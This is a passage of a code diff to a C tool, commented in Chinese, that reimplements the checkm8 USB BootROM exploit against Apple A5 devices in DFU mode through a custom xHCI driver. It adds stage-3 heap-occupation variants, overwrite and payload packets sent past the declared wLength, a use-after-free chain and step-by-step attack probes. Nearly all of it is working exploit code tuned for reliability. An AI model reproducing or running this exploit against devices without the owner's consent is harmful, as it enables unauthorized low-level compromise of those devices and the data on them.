         ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
-        Sleep(500);
+        a5x_reset_wait_ms();
     }
 
     /* ---------------- 阶段 3：heap occupation ---------------- */
@@ -2612,6 +3003,10 @@ static int a5x_pwn(unsigned long port)
     if (!getenv("A5X_FAST3")) {
         printf("      >>> 进入阶段3前状态 = %d  （参考是 7）\n", a7_dfu_state());
     }
+    if (getenv("A5X_S3_SCRIPT")) {
+        run_s3_script(getenv("A5X_S3_SCRIPT"));
+        goto a5x_tail;
+    }
     if (getenv("A5X_STAGE3_ASYNC")) {
         /* 用异步路径发阶段 3 的两笔溢出包 —— 目的是拿到 sent（同步路径看不到）。
            wLength 仍是 0x40 / 640，实发 0x80 / 704：0xCC 垫包 + 真数据，
@@ -2619,9 +3014,34 @@ static int a5x_pwn(unsigned long port)
         unsigned long sent2 = 0;
         unsigned long win2 = getenv("A5X_S3_WINDOW") ? strtoul(getenv("A5X_S3_WINDOW"), NULL, 10) : 20000;
 
-        ZeroMemory(buf, sizeof(buf));
-        do_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, buf, &cc);
-        printf("      no_leak(前置) cc=%lu\n", cc);
+        if (getenv("A5X_S3_SKIP_NOLEAK")) {
+            /* 诊断 A：跳过 no_leak，直接 overwrite。
+               用来验证 partial-big/reset 之后 stale 全局量是否还活着：
+               overwrite 第二包若变成 ACK（sent=128），说明前面完整 no_leak 的
+               Status OUT ZLP 确实是清掉 stale 状态的元凶。 */
+            printf("      no_leak(0x81) 跳过（诊断 A5X_S3_SKIP_NOLEAK）\n");
+        } else if (getenv("A5X_S3_PARTIAL_IN")) {
+            /* 诊断 B：用 async 实现“半截 no_leak”：
+               SETUP wLength=129 + Data Stage 只给 64B（发一个 IN 包），
+               async_ctrl 内部等待后 Stop EP + Restart EP0，不会像无 Status 的
+               submit_ctrl 那样把主机 EP0 卡死。
+               注意：xHC 在 64B 数据阶段完成后会立刻发 Status Stage 的 OUT ZLP，
+               它是否被设备当数据包处理（清 stale 全局量）需实测 cc/sent 判断。 */
+            unsigned long sent_nl = 0;
+            unsigned long win_nl = getenv("A5X_S3_NOLEAK_WIN") ? strtoul(getenv("A5X_S3_NOLEAK_WIN"), NULL, 10) : 1500;
+            busy_us(350);
+            g_asyncDataLen = 64;
+            g_asyncSetupDelay = 0;
+            cc = async_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, win_nl, &sent_nl);
+            g_asyncDataLen = 0;
+            printf("      no_leak(0x81) async 单包(Data64/w=129) cc=%lu sent=%lu resid=0x%lX\n",
+                   cc, sent_nl, g_lastResid);
+            busy_us(280);
+        } else {
+            ZeroMemory(buf, sizeof(buf));
+            do_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, buf, &cc);
+            printf("      no_leak(前置) cc=%lu\n", cc);
+        }
 
         memset(data, 0xCC, 0x40);
         memcpy(data + 0x40, g_a5_overwrite, 0x40);
@@ -2686,9 +3106,12 @@ static int a5x_pwn(unsigned long port)
     }
     }
 
-    Sleep(200);
+a5x_tail:
+    /* 参考 heap_occupation() 最后一包 send_out 返回后立刻 setUsbTaskState(RESET_DEVICE)，
+       中间不休息。A5X_TAIL_FAST=1 时同样立即复位，A5X_TAIL_WAIT 调复位后等待。 */
+    if (!getenv("A5X_TAIL_FAST")) Sleep(200);
     ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
-    Sleep(500);
+    Sleep(getenv("A5X_TAIL_WAIT") ? strtoul(getenv("A5X_TAIL_WAIT"), NULL, 10) : 500);
     ZeroMemory(ser, sizeof(ser));
     read_serial(ser, sizeof(ser));
     printf("  之后串号: %s\n", ser[0] ? ser : "(读不到)");
@@ -3624,6 +4047,136 @@ int main(int argc, char **argv)
     /* a5sp <port>：stall 之后的状态探测 */
     if (argc > 2 && strcmp(argv[1], "a5sp") == 0) {
         return a5probe_run(strtoul(argv[2], NULL, 0));
+    }
+
+    /* a5s2 <port>：阶段 2 逐步探测 */
+    if (argc > 2 && strcmp(argv[1], "a5s2") == 0) {
+        return a5s2_probe(strtoul(argv[2], NULL, 0));
+    }
+
+    /* a5s2a <port>：异步 Stop 看 128/64 的 resid */
+    if (argc > 2 && strcmp(argv[1], "a5s2a") == 0) {
+        return a5s2a_probe(strtoul(argv[2], NULL, 0));
+    }
+
+    /* a5s2b <port>：合规 2 包 vs 超 wLength 对照 */
+    if (argc > 2 && strcmp(argv[1], "a5s2b") == 0) {
+        return a5s2b_probe(strtoul(argv[2], NULL, 0));
+    }
+    /* splitest <port>：数据阶段分段（包间延迟）自检 */
+    if (argc > 2 && strcmp(argv[1], "splitest") == 0) {
+        return splitest_probe(strtoul(argv[2], NULL, 0));
+    }
+
+    /* a5st <port>：阶段 3 逐步诊断。端口复位后按 A5ST_STEPS 依次执行：
+         gs   读 DFU 状态（GET_STATUS）
+         nl   完整 no_leak（GET_DESCRIPTOR 129B 同步）
+         nla  async 单包 IN（Data=64 / wLength=129，随后 Stop+Restart EP0）
+         ov   overwrite（00/00 w=0x40 实发 0x80）
+         pay  payload（21/01 w=640 实发 704）
+         sub  只提交 Setup+Data64（无状态阶段）
+         rb   rebuild slot（主机侧重建，不发总线复位）
+         wait<us> 忙等 */
+    if (argc > 2 && strcmp(argv[1], "a5st") == 0) {
+        unsigned long port = strtoul(argv[2], NULL, 0);
+        unsigned long die[2], cc = 0, sent = 0;
+        static unsigned char data[0x800];
+        unsigned char buf[0x200];
+        char ser[256];
+        const char *steps = getenv("A5ST_STEPS");
+        char copy[512];
+        char *tok;
+
+        die[0] = port; die[1] = 0x103;
+        ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        Sleep(300);
+        read_serial(ser, sizeof(ser));
+        printf("dev: %s\n", ser[0] ? ser : "(读不到)");
+        if (!steps) steps = "gs,ov,gs,pay,gs";
+        strncpy(copy, steps, sizeof(copy) - 1);
+        copy[sizeof(copy) - 1] = 0;
+        tlog_open();
+        tlog_mark("A5-a5st");
+        for (tok = strtok(copy, ","); tok; tok = strtok(NULL, ",")) {
+            while (*tok == ' ') tok++;
+            if (strcmp(tok, "gs") == 0) {
+                printf("  [gs] state=%d\n", a7_dfu_state());
+            } else if (strcmp(tok, "nl") == 0) {
+                ZeroMemory(buf, sizeof(buf));
+                cc = 0;
+                do_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, buf, &cc);
+                printf("  [nl] full no_leak cc=%lu\n", cc);
+            } else if (strcmp(tok, "nla") == 0) {
+                unsigned long s_nl = 0;
+                unsigned long win_nl = getenv("A5ST_NL_WIN") ? strtoul(getenv("A5ST_NL_WIN"), NULL, 10) : 1500;
+                g_asyncDataLen = 64; g_asyncSetupDelay = 0;
+                cc = async_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, win_nl, &s_nl);
+                g_asyncDataLen = 0;
+                printf("  [nla] async single-IN d=64/w=129 cc=%lu sent=%lu resid=0x%lX\n",
+                       cc, s_nl, g_lastResid);
+            } else if (strcmp(tok, "ov") == 0) {
+                memset(data, 0xCC, 0x40);
+                memcpy(data + 0x40, g_a5_overwrite, 0x40);
+                g_asyncDataLen = 0x80; g_asyncSetupDelay = 400;
+                sent = 0; cc = 0;
+                cc = async_ctrl(0x00, 0x00, 0, 0, 0x40, data, 20000, &sent);
+                g_asyncDataLen = 0; g_asyncSetupDelay = 0;
+                printf("  [ov] overwrite 128/64 sent=%lu cc=%lu resid=0x%lX\n", sent, cc, g_lastResid);
+            } else if (strcmp(tok, "pay") == 0) {
+                memset(data, 0xCC, 0x40);
+                memcpy(data + 0x40, g_a5_payload_8942, 640);
+                g_asyncDataLen = 704; g_asyncSetupDelay = 1300;
+                sent = 0; cc = 0;
+                cc = async_ctrl(0x21, 1, 0, 0, 640, data, 20000, &sent);
+                g_asyncDataLen = 0; g_asyncSetupDelay = 0;
+                printf("  [pay] payload 704/640 sent=%lu cc=%lu resid=0x%lX\n", sent, cc, g_lastResid);
+            } else if (strcmp(tok, "sub") == 0) {
+                cc = submit_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, 64);
+                printf("  [sub] submit Setup+Data64 cc=%lu\n", cc);
+            } else if (strcmp(tok, "rb") == 0) {
+                unsigned long d6[2] = {0, 0};
+                int r = ioctl(IMAG_XHCI_REBUILD, NULL, 0, d6, sizeof(d6), NULL);
+                printf("  [rb] rebuild rc=%d slot=%lu st=%lu\n", r, d6[0], d6[1]);
+            } else if (strncmp(tok, "wait", 4) == 0) {
+                busy_us(strtoul(tok + 4, NULL, 10));
+                printf("  [wait] %s\n", tok + 4);
+            } else {
+                printf("  [?] unknown step %s\n", tok);
+            }
+        }
+        return 0;
+    }
+
+    /* paytest <port>：单独测 payload 形状（class DNLOAD 21/01 w=0x280 实发 0x2C0）
+       在“不跑阶段 1/2 的当前 DFU 状态”下，第 11 包（超 wLength）是 ACK 还是 NAK。
+       用来区分：超 wLength 包 NAK 是设备通用规则，还是前序 UAF 链的差异。 */
+    if (argc > 2 && strcmp(argv[1], "paytest") == 0) {
+        unsigned long port = strtoul(argv[2], NULL, 0);
+        unsigned long die[2], cc = 0, sent = 0;
+        unsigned char data[0x400];
+        char ser[256];
+        int st;
+
+        die[0] = port; die[1] = 0x103;
+        ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        Sleep(300);
+        read_serial(ser, sizeof(ser));
+        printf("dev: %s\n", ser[0] ? ser : "(读不到)");
+        tlog_open();
+        tlog_mark("A5-paytest");
+        st = a7_dfu_state();
+        printf("起始状态=%d\n", st);
+
+        memset(data, 0xCC, 0x40);
+        memset(data + 0x40, 0xAA, 640);
+        g_asyncDataLen = 704;
+        g_asyncSetupDelay = 1300;
+        cc = async_ctrl(0x21, 1, 0, 0, 640, data, 20000, &sent);
+        g_asyncDataLen = 0; g_asyncSetupDelay = 0;
+        printf("payload(704/640) sent=%lu cc=%lu resid=0x%lX\n", sent, cc, g_lastResid);
+        st = a7_dfu_state();
+        printf("之后状态=%d\n", st);
+        return 0;
     }
 
     /* a5x <port>：checkm8-a5 一比一复刻 */
